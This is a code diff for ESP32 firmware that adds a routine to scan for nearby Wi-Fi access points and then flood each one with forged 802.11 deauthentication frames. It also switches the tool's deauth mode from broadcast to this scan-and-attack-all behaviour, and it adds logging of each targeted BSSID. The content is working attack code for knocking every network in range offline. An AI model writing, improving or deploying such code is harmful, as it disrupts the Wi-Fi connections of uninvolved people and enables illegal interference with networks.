@@ -9,6 +9,10 @@
 #define DEAUTH_PACKET_SIZE 26
 #define DEAUTH_CHANNEL_MAX 13
 #define DEAUTH_BURST_COUNT 16
+#define MAX_AP_SCAN 20
+
+static wifi_ap_record_t scanned_aps[MAX_AP_SCAN];
+static uint16_t scanned_ap_count = 0;
 
 byte channelGroup_1[] = {2, 5, 8, 11};
 byte channelGroup_2[] = {26, 29, 32, 35};
@@ -36,8 +40,35 @@ uint8_t deauthPacket[DEAUTH_PACKET_SIZE] = {
   0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
   0x00, 0x00, 0xF0, 0xFF, 0x02, 0x00
 };
-static bool wifiInit = false;
 
+void scanAPs() {
+  initDeauth();
+  scanned_ap_count = 0;   // <-- reset before scan
+  esp_err_t err = esp_wifi_scan_start(NULL, true);
+  if (err != ESP_OK) {
+    Serial.printf("scan_start failed: %d\n", err);
+    return;
+  }
+  scanned_ap_count = MAX_AP_SCAN;   // <-- set max before get
+  err = esp_wifi_scan_get_ap_records(&scanned_ap_count, scanned_aps);
+  if (err != ESP_OK) {
+    Serial.printf("scan_get_ap_records failed: %d\n", err);
+    scanned_ap_count = 0;
+    return;
+  }
+  Serial.printf("scan found %d APs\n", scanned_ap_count);
+}
+
+void deauthAllAPs() {
+  scanAPs();
+  for (int i = 0; i < scanned_ap_count; i++) {
+    uint8_t* bssid = scanned_aps[i].bssid;
+    uint8_t ch = scanned_aps[i].primary;
+    sendDeauth(bssid, ch);
+  }
+}
+
+static bool wifiInit = false;
 void initDeauth() {
   if (!wifiInit) {
     Serial.printf("initDeauth()\n");
@@ -82,7 +113,13 @@ void sendDeauth(uint8_t* bssid, uint8_t channel) {
     memcpy(&deauthPacket[16], bssid, 6); // AP address
     esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
     for (int i = 0; i < DEAUTH_BURST_COUNT; i++) {
-        esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, false);
+        esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, true);
+        if (err != ESP_OK) {
+            Serial.printf("Failed to send deauth packet: %d\n", err);
+        } else {
+            Serial.printf("Deauth packet sent to BSSID %02X:%02X:%02X:%02X:%02X:%02X on channel %d\n",
+                          bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5], channel);
+        }
     }
 }
 
@@ -639,7 +676,7 @@ void loop() {
   if (current == ACTIVE_MODE) {
 
     if (current_Mode == DEAUTH_MODULE) {
-      broadcastDeauth();
+      deauthAllAPs();
       return;
     }
 
